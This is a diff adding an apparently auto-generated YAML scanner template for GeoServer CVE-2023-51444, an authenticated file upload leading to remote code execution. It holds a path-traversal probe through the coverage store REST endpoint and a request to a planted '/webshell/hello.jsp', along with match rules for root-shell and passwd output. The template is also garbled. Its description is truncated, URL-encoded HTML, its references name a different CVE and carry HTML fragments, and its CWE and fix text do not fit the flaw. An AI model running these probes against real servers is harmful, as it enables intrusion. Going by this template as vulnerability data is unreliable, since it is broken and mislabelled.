@@ -1,0 +1,84 @@
+Id:
+VulnIde: 'vuln-Tss-7385'
+Name: 'GeoServer 后台文件上传致远程代码执行漏洞（CVE-2023-51444）'
+CVEId: 'CVE-2023-51444'
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: GET
+    Url: '/webshell/hello.jsp'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+  - Method: GET
+    Url: '/geoserver/rest/workspaces/sf/coveragestores/sfdem/file.a?filename=../../../../../../../../../../pwd.txt'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      uid=0(root)
+      uid=33(www-data)
+      root:x:0:0
+      root:!:0:0
+      total  
+      <li>total
+      directory listing
+      phpinfo()
+      PHP Version
+      HELLO_RCE
+       System.Runtime
+TestDepth: single-domain
+Verification: unverified
+Confidence: 50
+Author: TestSecScan
+CweId: 'CWE-78'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】GeoServer 后台文件上传致远程代码执行漏洞（CVE-2023-51444）
+  
+  【复现要点（语料节选）】
+  %3C!doctype lake%3E%3Cmeta name="doc-version" content="1" /%3E%3Cmeta name="viewport" content="fixed" /%3E%3Cmeta name="typography" content="classic" /%3E%3Cmeta name="paragraphSpacing" content="relax" /%3E%3Ch3 data-lake-id="vrRe3" id="vrRe3"%3E%3Cspan data-lake-id="u20e0975c" id="u20e0975c"%3E漏洞信息%3C/span%3E%3C/h3%3E%3Ch4 data-lake-id="SScVT" id="SScVT"%3E%3Cspan data-lake-id="u92628749" id="u92628749"%3E影响版本%3C/span%3E%3C/h4%3E%3Cp data-lake-id="u426e8606" id="u426e8606"%3E%3Cspan data-lake-id="u6a3bf3f2" id="u6a3bf3f2"%3EGeoServer < 2.23.4%3C/span%3E%3C/p%3E%3Cp data-lake-id="ud6ef8b79" id="ud6ef8b79"%3E%3Cspan data-lake-id="u5c4855e4" id="u5c4855e4"%3E2.24.0 <= GeoServer < 2.24.1%3C/span%3E%3C/p%3E%3Ch4 data-lake-id="kPAJa" id="kPAJa"%3E%3Cspan data-lake-id="u8654781b" id="u8654781b"%3E漏洞描述%3C/span%3E%3C/h4%3E%3Cp data-lake-id="u7c6df3c3" id="u7c6df3c3"%3E%3Cspan data-lake-id="ucef29cc6" id="ucef29cc6"%3E存在一个任意文件上传漏洞，该漏洞使具有通过 REST Coverage Store API 修改 Coverage Store 权限的经过身份验证的管理员能够将任意文件内容上传到任意文件位置，从而导致远程代码执行%3C/span%3E%3C/p%3E%3Cp data-lake-id="ub2ce5870" id="ub2ce5870"%3E%3Cspan data-lake-id="ued8c319a" id="ued8c319a"%3E该漏洞需要登录后利用，也就是后台 rce%3C/span%3E%3C/p%3E%3Ch3 data-lake-
+  
+  【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+  【语料来源】xsssql（xsssql/aid-18678）
+Solution: |-
+  禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=118678
+  https://github.com/vulhub/vulhub/blob/master/geoserver/CVE-2023-25157
+  https://github.com/vulhub/vulhub/blob/master/geoserver/CVE-2023-25157%3C/span%3E%3C/a%3E%3C/p%3E%3Cp
+  https://github.com/geoserver/geoserver/commit/fe235b3bb1d7f05751a4a2ef5390c36f5c9e78ae
+PocType: yaml
+PocNum: 2
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: GeoServer 后台文件上传致远程代码执行漏洞（CVE-2023-51444）
+    Description: |
+      【语料描述】GeoServer 后台文件上传致远程代码执行漏洞（CVE-2023-51444）
+      
+      【复现要点（语料节选）】
+      %3C!doctype lake%3E%3Cmeta name="doc-version" content="1" /%3E%3Cmeta name="viewport" content="fixed" /%3E%3Cmeta name="typography" content="classic" /%3E%3Cmeta name="paragraphSpacing" content="relax" /%3E%3Ch3 data-lake-id="vrRe3" id="vrRe3"%3E%3Cspan data-lake-id="u20e0975c" id="u20e0975c"%3E漏洞信息%3C/span%3E%3C/h3%3E%3Ch4 data-lake-id="SScVT" id="SScVT"%3E%3Cspan data-lake-id="u92628749" id="u92628749"%3E影响版本%3C/span%3E%3C/h4%3E%3Cp data-lake-id="u426e8606" id="u426e8606"%3E%3Cspan data-lake-id="u6a3bf3f2" id="u6a3bf3f2"%3EGeoServer < 2.23.4%3C/span%3E%3C/p%3E%3Cp data-lake-id="ud6ef8b79" id="ud6ef8b79"%3E%3Cspan data-lake-id="u5c4855e4" id="u5c4855e4"%3E2.24.0 <= GeoServer < 2.24.1%3C/span%3E%3C/p%3E%3Ch4 data-lake-id="kPAJa" id="kPAJa"%3E%3Cspan data-lake-id="u8654781b" id="u8654781b"%3E漏洞描述%3C/span%3E%3C/h4%3E%3Cp data-lake-id="u7c6df3c3" id="u7c6df3c3"%3E%3Cspan data-lake-id="ucef29cc6" id="ucef29cc6"%3E存在一个任意文件上传漏洞，该漏洞使具有通过 REST Coverage Store API 修改 Coverage Store 权限的经过身份验证的管理员能够将任意文件内容上传到任意文件位置，从而导致远程代码执行%3C/span%3E%3C/p%3E%3Cp data-lake-id="ub2ce5870" id="ub2ce5870"%3E%3Cspan data-lake-id="ued8c319a" id="ued8c319a"%3E该漏洞需要登录后利用，也就是后台 rce%3C/span%3E%3C/p%3E%3Ch3 data-lake-
+      
+      【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+      【语料来源】xsssql（xsssql/aid-18678）
+    Solution: |
+      禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Remote Code Execution (xsssql aid-18678)
+    Description: |
+      [Corpus] Remote Code Execution in the component described by the article (aid-18678). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Never pass untrusted input to command/code execution functions; validate with allowlists; upgrade affected components promptly; restrict runtime account privileges.
+    AffectedProducts: ""
